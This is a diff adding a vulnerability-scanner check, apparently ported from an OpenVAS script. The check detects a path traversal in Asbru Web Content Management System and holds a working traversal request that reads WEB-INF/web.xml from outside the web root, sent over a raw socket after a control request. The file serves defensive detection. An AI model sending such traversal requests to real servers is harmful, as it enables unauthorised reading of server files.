@@ -1,0 +1,97 @@
+# Asbru Web Content Management System WEB-INF/web.xml path traversal (no CVE)
+#
+# Asbru WCM serves the content of files outside its web root when the path
+# climbs out with "../": GET /../../../../../WEB-INF/web.xml returns the
+# servlet deployment descriptor, whose display-name names the product and
+# which lists the GET / POST / "Configuration file" parameters. The descriptor
+# holds no credentials, only a few markers of it are recorded.
+#
+# Detection (QoD 75, read-only):
+#   1. Control: the same traversal to a random absent file under WEB-INF must
+#      not carry the product display-name.
+#   2. GET <dir>/../../../../../WEB-INF/web.xml : the reply holds the
+#      display-name element and the three descriptor markers.
+# The raw request goes through tcp_connect because an HTTP client would
+# normalise the "../" sequences. Directories tried: site root, /asbru-cms, /asbru.
+#
+# Ported from OpenVAS/Greenbone NASL 2016/gb_asbru_web_content_mgnt_sys_mult_vuln.nasl (GPL-2.0-only);
+# improvement: a random-absent-file control (tells a catch-all reply from a real traversal).
+uid: 1cd4014b-e7b7-445c-9f4f-9e8e8ea88738
+name: "Asbru Web Content Management System path traversal reads WEB-INF/web.xml"
+description: |
+  Asbru Web Content Management System serves files outside its web root when
+  the request path climbs out with "../" sequences, exposing the WEB-INF
+  deployment descriptor.
+
+  This check sends the traversal request for WEB-INF/web.xml, using a raw
+  socket so the sequences reach the server unchanged, at the site root,
+  /asbru-cms and /asbru. The finding is reported when the reply carries the
+  product display-name and the descriptor markers while the same traversal to a
+  random absent file does not. Only marker names are recorded.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [asbru, cms, java, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.asbru-cms.com/"
+
+steps:
+  - id: gen
+    action: script
+    store_as: rnd
+    code: |
+      #{ name: "noctis" + rand_str(10) }
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+    loop:
+      over: ["", "/asbru-cms", "/asbru"]
+      var: as_dir
+
+  - id: init-lfi
+    action: set_var
+    var_name: lfi
+    var_value: {connected: false, banner: ""}
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{as_dir}}/../../../../../WEB-INF/{{rnd.name}}.xml HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: lfi
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{as_dir}}/../../../../../WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 15
+    condition: 'ctl.connected && type_of(ctl.banner) == "string" && stridx(ctl.banner, "Asbru Web Content Management System") < 0'
+    store_as: lfi
+
+  - id: check
+    action: script
+    code: |
+      let b = if type_of(lfi.banner) == "string" { lfi.banner } else { "" };
+      #{ ok: stridx(b, "<display-name>Asbru Web Content Management System</display-name>") >= 0 && stridx(b, ">GET<") >= 0 && stridx(b, ">POST<") >= 0 && stridx(b, ">Configuration file<") >= 0 }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Asbru Web Content Management System path traversal"
+        description: "A request for <dir>/../../../../../WEB-INF/web.xml returned the deployment descriptor of Asbru Web Content Management System, while a traversal to a random absent file did not: files outside the web root can be read."
+        remediation: "Update Asbru Web Content Management System to a release that rejects ../ sequences in the request path, and block access to WEB-INF."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{as_dir}}/../../../../../WEB-INF/web.xml returned the Asbru display-name and the GET, POST and Configuration file markers of the descriptor"
+      stop: true
